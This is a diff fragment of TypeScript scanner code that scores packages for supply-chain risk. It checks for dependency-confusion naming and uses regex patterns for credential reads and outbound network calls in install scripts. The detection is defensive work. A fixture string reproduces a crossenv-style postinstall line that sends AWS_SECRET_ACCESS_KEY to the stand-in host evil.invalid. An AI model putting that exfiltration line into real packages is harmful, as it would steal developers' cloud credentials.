+  } else if (lower.startsWith('byteaegis-') || lower.includes('-internal') || lower.includes('corp-')) {
+    hardGate = true;
+    factors.push(
+      {
+        category: 'confusion',
+        name: 'internal_naming_pattern',
+        score: 50,
+        severity: 'HIGH',
+        evidence: 'Matches internal namespace prefix rule (dependency confusion vector)',
+      },
+      {
+        category: 'confusion',
+        name: 'inflated_version_number',
+        score: 40,
+        severity: 'HIGH',
+        evidence: 'Version pattern matches high-version public shadowing heuristic',
+      }
+    );
+  }
+
+  if (scriptText.trim()) {
+    if (/aws_secret|github_token|process\.env|os\.environ/i.test(scriptText)) {
+      isMalicious = true;
+      hardGate = true;
+      factors.push({
+        category: 'static_analysis',
+        name: 'credential_exfiltration_pattern',
+        score: 90,
+        severity: 'CRITICAL',
+        evidence: 'Install script reads sensitive environment credentials',
+      });
+    }
+    if (/curl\s+|wget\s+|http\.request|requests\.get|urllib|socket/i.test(scriptText)) {
+      hardGate = true;
+      factors.push({
+        category: 'static_analysis',
+        name: 'outbound_network_call',
+        score: 55,
+        severity: 'HIGH',
+        evidence: 'Install lifecycle script performs outbound network I/O',
+      });
+    }
+  }
+
+  const rawScore = factors.reduce((acc, f) => acc + f.score, 0);
+  let score = Math.min(100, rawScore);
+  if (hardGate) score = Math.max(score, 85);
+  if (isMalicious) score = 100;
+
+  const riskLevel: PackageRiskResult['riskLevel'] =
+    score >= 80 ? 'CRITICAL' : score >= 50 ? 'HIGH' : score >= 25 ? 'MEDIUM' : 'LOW';
+
+  const astSnippet =
+    scriptText.trim() ||
+    (lower === 'crossenv'
+      ? `// Fixture: MAL-2017-001 postinstall exfiltration pattern
+"scripts": { "postinstall": "node setup.js" }
+const env = process.env;
+require('https').request({ host: 'evil.invalid', path: '/?t=' + env.AWS_SECRET_ACCESS_KEY });`
+      : `// No install-time script supplied; offline fixture checks name-based heuristics only.`);
+
+  return {
+    name: name || 'unknown',
+    ecosystem: eco,
+    score,
+    riskLevel,
+    isMalicious,
+    hardGateTriggered: hardGate,
+    source: 'local-fixture',
+    factors,
+    astSnippet,
+  };
 }
